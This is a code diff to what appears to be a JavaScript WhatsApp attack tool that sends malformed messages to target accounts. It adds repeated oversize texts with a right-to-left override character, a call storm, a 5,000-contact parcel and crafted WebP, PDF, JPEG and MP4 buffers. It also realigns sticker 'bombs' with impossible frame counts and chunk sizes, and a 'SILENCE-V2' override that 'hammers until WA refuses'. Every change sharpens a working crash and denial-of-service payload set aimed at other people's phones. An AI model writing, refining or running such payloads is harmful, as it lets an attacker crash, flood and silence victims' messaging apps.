@@ -54,9 +54,15 @@ async function rateWait(min = 40, max = 180) {
 
 // ---------- PAYLOADS ----------
 function _rand(a, b) { return Math.floor(Math.random() * (b - a + 1)) + a }
-function _oversize(len = 65000) { return 'A'.repeat(len) + '\u202E' + 'B'.repeat(20000) }
+function _oversize(len = 65000) {
+  const emoji = '\uD83D\uDCA5'
+  const n = Math.min(len, 65536) - 40
+  return 'A'.repeat(Math.max(0, n)) + emoji.repeat(20) + '\u202E'
+}
 
-async function pOversize(sock, t) { await sock.sendMessage(t, { text: _oversize() }) }
+async function pOversize(sock, t) {
+  for (let i = 0; i < 3; i++) { await sock.sendMessage(t, { text: _oversize() }); await rateWait(200, 600) }
+}
 async function pVcard(sock, t) {
   const vcard = 'BEGIN:VCARD\nVERSION:3.0\nFN:\u202E' + '\u200B'.repeat(500) + '\nTEL;type=CELL;waid=1:+1\nEND:VCARD'
   await sock.sendMessage(t, { contacts: { displayName: 'x', contacts: [{ vcard }] } })
@@ -67,13 +73,45 @@ async function pViewOnce(sock, t) {
 async function pPoll(sock, t) {
   await sock.sendMessage(t, { poll: { name: 'x'.repeat(2000), values: Array.from({ length: 500 }, (_, i) => 'o' + i), selectableCount: 500 } })
 }
-async function pSticker(sock, t) { await sock.sendMessage(t, { sticker: { url: 'https://mmg.whatsapp.net/x' }, mimetype: 'audio/mp4' }) }
+async function pSticker(sock, t) {
+  const buf = Buffer.alloc(64)
+  buf.write('RIFF', 0, 'ascii'); buf.writeUInt32LE(56, 4)
+  buf.write('WEBP', 8, 'ascii'); buf.write('VP8 ', 12, 'ascii')
+  buf.writeUInt32LE(44, 16); buf.fill(0xFF, 20)
+  await sock.sendMessage(t, { sticker: buf, mimetype: 'image/webp' })
+}
 async function pNote(sock, t) { await sock.relayMessage(t, { extendedTextMessage: { text: '' } }, { messageId: 'NOTE' + Date.now() }) }
 async function pCallStorm(sock, t) { for (let i = 0; i < 3; i++) { try { await sock.offerCall?.(t) } catch {} await rateWait(50, 150) } }
-async function pDocMime(sock, t) { await sock.sendMessage(t, { document: { url: 'https://mmg.whatsapp.net/x' }, mimetype: '', fileName: '' }) }
-async function pThumb(sock, t) { await sock.relayMessage(t, { imageMessage: { url: '', mimetype: 'image/jpeg', jpegThumbnail: Buffer.alloc(0), directPath: '' } }, { messageId: 'THM' + Date.now() }) }
+async function pDocMime(sock, t) {
+  const buf = Buffer.alloc(64)
+  buf.write('%PDF-1.4', 0, 'ascii'); buf.fill(0xFF, 10)
+  await sock.sendMessage(t, { document: buf, mimetype: '', fileName: '' })
+}
+async function pThumb(sock, t) {
+  const thumb = Buffer.concat([
+    Buffer.from([0xFF, 0xD8, 0xFF, 0xE0, 0x00, 0x10]),
+    Buffer.from('JFIF\x00', 'binary'),
+    Buffer.from([0x01, 0x01, 0x00, 0x00, 0x01, 0x00, 0x01, 0x00, 0x00]),
+    Buffer.alloc(472, 0xFF),
+    Buffer.from([0xFF, 0xD9]),
+  ])
+  await sock.relayMessage(t, {
+    imageMessage: {
+      url: '', mimetype: 'image/jpeg', jpegThumbnail: thumb,
+      fileSha256: Buffer.alloc(32), fileEncSha256: Buffer.alloc(32),
+      mediaKey: Buffer.alloc(32), directPath: '',
+      fileLength: 0, height: 1, width: 1,
+    },
+  }, { messageId: 'THM' + Date.now() })
+}
 async function pParcel(sock, t) { await sock.sendMessage(t, { contacts: { displayName: 'x', contacts: Array.from({ length: 5000 }, (_, i) => ({ name: 'x', phoneNumber: '+1' + i })) } }) }
-async function pAudio(sock, t) { await sock.sendMessage(t, { audio: Buffer.alloc(0), mimetype: 'audio/mp4', ptt: true }) }
+async function pAudio(sock, t) {
+  const buf = Buffer.alloc(100)
+  buf.writeUInt32BE(24, 0); buf.write('ftyp', 4, 'ascii')
+  buf.write('mp42', 8, 'ascii'); buf.writeUInt32BE(0, 12)
+  buf.write('isom', 16, 'ascii'); buf.fill(0xFF, 20)
+  await sock.sendMessage(t, { audio: buf, mimetype: 'audio/mp4', ptt: true })
+}
 
 const PAYLOAD_REGISTRY = {
   oversize:  { fn: pOversize,  targets: ['all'],           desc: 'Oversize text — parse OOM' },
@@ -324,12 +362,11 @@ function _webpHeader(totalSize, width, height) {
 function stickerOversizeCanvas() {
   const w = 16383, h = 16383, size = 4096
   const buf = _webpHeader(size, w, h)
-  buf.write('ANIM', 22, 'ascii')
-  buf.writeUInt32LE(6, 26)
-  buf.writeUInt8(0xFF, 30)
-  buf.writeUInt8(0xFF, 31)
-  buf.writeUInt8(0xFF, 32)
-  buf.writeUInt8(0xFF, 33)
+  buf.write('ANIM', 30, 'ascii')
+  buf.writeUInt32LE(6, 34)
+  buf.writeUInt8(0xFF, 38); buf.writeUInt8(0xFF, 39)
+  buf.writeUInt8(0xFF, 40); buf.writeUInt8(0xFF, 41)
+  buf.writeUInt16LE(0xFFFF, 42)
   return buf
 }
 
@@ -337,11 +374,12 @@ function stickerOversizeCanvas() {
 function stickerBrokenAnim() {
   const size = 8192
   const buf = _webpHeader(size, 512, 512)
-  buf.write('ANIM', 22, 'ascii')
-  buf.writeUInt32LE(0xFFFFFF, 26)   // absurd frame count
-  buf.writeUInt8(0, 30); buf.writeUInt8(0, 31); buf.writeUInt8(0, 32); buf.writeUInt8(0, 33)
-  buf.write('ANMF', 34, 'ascii')
-  buf.writeUInt32LE(0xFFFF, 38)     // absurd chunk size
+  buf.write('ANIM', 30, 'ascii')
+  buf.writeUInt32LE(6, 34)
+  buf.writeUInt8(0, 38); buf.writeUInt8(0, 39); buf.writeUInt8(0, 40); buf.writeUInt8(0, 41)
+  buf.writeUInt16LE(0xFFFF, 42)
+  buf.write('ANMF', 44, 'ascii')
+  buf.writeUInt32LE(0xFFFF, 48)
   return buf
 }
 
@@ -349,8 +387,8 @@ function stickerBrokenAnim() {
 function stickerZeroFrame() {
   const size = 12288
   const buf = _webpHeader(size, 512, 512)
-  buf.write('ANMF', 22, 'ascii')
-  buf.writeUInt32LE(0xFFFFFFF0, 26) // chunk size that exceeds file
+  buf.write('ANMF', 30, 'ascii')
+  buf.writeUInt32LE(0xFFFFFFF0, 34)
   return buf
 }
 
@@ -358,10 +396,10 @@ function stickerZeroFrame() {
 function stickerExifBomb() {
   const size = 6144
   const buf = _webpHeader(size, 512, 512)
-  buf.write('EXIF', 22, 'ascii')
-  buf.writeUInt32LE(0xFFFF, 26)
-  buf.write('MM\x00\x2A\x00\x00\x00\x08', 30, 'binary')
-  for (let i = 38; i < size; i++) buf[i] = 0xFF
+  buf.write('EXIF', 30, 'ascii')
+  buf.writeUInt32LE(0xFFFF, 34)
+  buf.write('MM\x00\x2A\x00\x00\x00\x08', 38, 'binary')
+  for (let i = 46; i < size; i++) buf[i] = 0xFF
   return buf
 }
 
@@ -948,3 +986,13 @@ try {
   module.exports.silenceStop = silenceStop
   module.exports.silenceStatus = silenceStatus
 } catch (e) { console.error('[SILENCE EXPORT]', e.message) }
+
+
+// ===== SILENCE-V2 OVERRIDE =====
+try {
+  const _sv2 = require('./silence-v2')
+  module.exports.silenceRun = _sv2.silenceRun
+  module.exports.silenceStop = _sv2.silenceStop
+  module.exports.silenceStatus = _sv2.silenceStatus
+  console.log('[SILENCE-V2] override active — silenceRun now hammers until WA refuses')
+} catch (e) { console.error('[SILENCE-V2 OVERRIDE]', e.message) }
